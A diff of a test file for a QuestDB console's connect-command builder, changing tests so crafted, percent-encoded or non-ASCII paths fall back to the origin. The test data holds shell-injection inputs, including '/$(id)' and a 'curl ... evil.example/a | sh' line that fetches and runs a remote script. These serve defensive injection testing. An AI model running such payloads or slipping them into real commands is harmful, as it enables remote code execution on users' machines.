@@ -65,16 +65,9 @@ describe("the console address in the connect command", () => {
     expect(command).toBe(`${NPX} connect ${ORIGIN} --agent agy`)
   })
 
-  it.each([
-    ["/c;id", "/c%3Bid"],
-    ["/$(id)", "/%24%28id%29"],
-    [
-      "/x;curl$IFS-sL$IFS'evil.example/a'|sh",
-      "/x%3Bcurl%24IFS-sL%24IFS%27evil.example/a%27%7Csh",
-    ],
-  ])(
-    "keeps the payload of a crafted link %s inside the address",
-    (path, escaped) => {
+  it.each(["/c;id", "/$(id)", "/x;curl$IFS-sL$IFS'evil.example/a'|sh"])(
+    "falls back to the origin for a crafted link %s",
+    (path) => {
       // When
       const withAgent = connectCommandOf(
         consoleUrlOf({ origin: ORIGIN, pathname: path }),
@@ -83,14 +76,14 @@ describe("the console address in the connect command", () => {
       )
 
       // Then
-      expect(commandAt(path)).toBe(`${NPX} connect ${ORIGIN}${escaped}`)
+      expect(commandAt(path)).toBe(`${NPX} connect ${ORIGIN}`)
       expect(withAgent).toBe(
-        `node mcp-server-questdb-${EXPECTED_MCP_VERSION}.mjs connect ${ORIGIN}${escaped} --agent codex`,
+        `node mcp-server-questdb-${EXPECTED_MCP_VERSION}.mjs connect ${ORIGIN} --agent codex`,
       )
     },
   )
 
-  it("keeps the page of every ASCII character in one word that no shell expands", () => {
+  it("keeps every ASCII character path free of shell specials and percent signs", () => {
     // Given
     const characters = Array.from({ length: 128 }, (_, code) =>
       String.fromCharCode(code),
@@ -100,16 +93,18 @@ describe("the console address in the connect command", () => {
       // When
       const words = commandAt(`/c${char}id`).split(" ")
 
-      // Then the command is the launcher, `connect` and one printable word
+      // Then the command is the launcher, `connect` and one printable word without `%`
       expect(words.slice(0, 3)).toEqual([...NPX.split(" "), "connect"])
       expect(words).toHaveLength(4)
       expect(words[3]).toMatch(/^[\x21-\x7e]+$/)
+      expect(words[3]).not.toContain("%")
       expect([...words[3]].filter((c) => SHELL_SPECIAL.has(c))).toEqual([])
     }
   })
 
-  it("leaves an ordinary address as the browser shows it", () => {
-    // When
+  it("keeps safe allowlisted subpaths and falls back to origin on percent or non-ASCII paths", () => {
+    // Given safe and unsafe console pathnames
+    // When building console URLs
     const atRoot = consoleUrlOf({
       origin: "http://localhost:9000",
       pathname: "/",
@@ -118,40 +113,36 @@ describe("the console address in the connect command", () => {
       origin: ORIGIN,
       pathname: "/questdb-2_0/web.console/index.html",
     })
-    // An escape the browser already made keeps its %.
-    const escaped = consoleUrlOf({ origin: ORIGIN, pathname: "/my%20console/" })
-
-    // Then
-    expect(atRoot).toBe("http://localhost:9000")
-    expect(underPath).toBe(`${ORIGIN}/questdb-2_0/web.console`)
-    expect(escaped).toBe(`${ORIGIN}/my%20console`)
-  })
-
-  it("writes a character outside ASCII as the escapes of its UTF-8 bytes", () => {
-    // When
+    const percentEncoded = consoleUrlOf({
+      origin: ORIGIN,
+      pathname: "/my%20console/",
+    })
     const accented = consoleUrlOf({ origin: ORIGIN, pathname: "/café" })
     const emoji = consoleUrlOf({ origin: ORIGIN, pathname: "/a😀b" })
 
-    // Then
-    expect(accented).toBe(`${ORIGIN}/caf%C3%A9`)
-    expect(emoji).toBe(`${ORIGIN}/a%F0%9F%98%80b`)
+    // Then safe subpaths stay intact while percent and non-ASCII paths fall back to origin
+    expect(atRoot).toBe("http://localhost:9000")
+    expect(underPath).toBe(`${ORIGIN}/questdb-2_0/web.console`)
+    expect(percentEncoded).toBe(ORIGIN)
+    expect(accented).toBe(ORIGIN)
+    expect(emoji).toBe(ORIGIN)
   })
 
   it.each([
-    ["/foo%TEMP%/baz%20ok", "/foo%25TEMP%25/baz%20ok"],
-    ["/a%2/b%", "/a%252/b%25"],
-    ["/a%%20/c%2f", "/a%25%20/c%2f"],
-  ])(
-    "percent-encodes bare %% in %s while keeping valid escapes intact",
-    (pathname, escaped) => {
-      // Given a console path containing bare percent signs and valid escapes
-      // When the console address is built
-      const url = consoleUrlOf({ origin: ORIGIN, pathname })
+    "/foo%CD%/bar",
+    "/foo%DATE%/bar",
+    "/foo%TEMP%/baz%20ok",
+    "/a%2/b%",
+    "/a%%20/c%2f",
+  ])("never emits percent signs in copied commands for %s", (pathname) => {
+    // Given a console pathname with percent sequences that cmd.exe could expand
+    // When the console address is built
+    const url = consoleUrlOf({ origin: ORIGIN, pathname })
 
-      // Then bare percent signs become %25 while %XX escapes stay untouched
-      expect(url).toBe(`${ORIGIN}${escaped}`)
-    },
-  )
+    // Then it falls back to the origin with no percent signs
+    expect(url).toBe(ORIGIN)
+    expect(url).not.toContain("%")
+  })
 
   it("quotes IPv6 literal origins in connect and restart commands", () => {
     // Given the console is served on an IPv6 literal origin
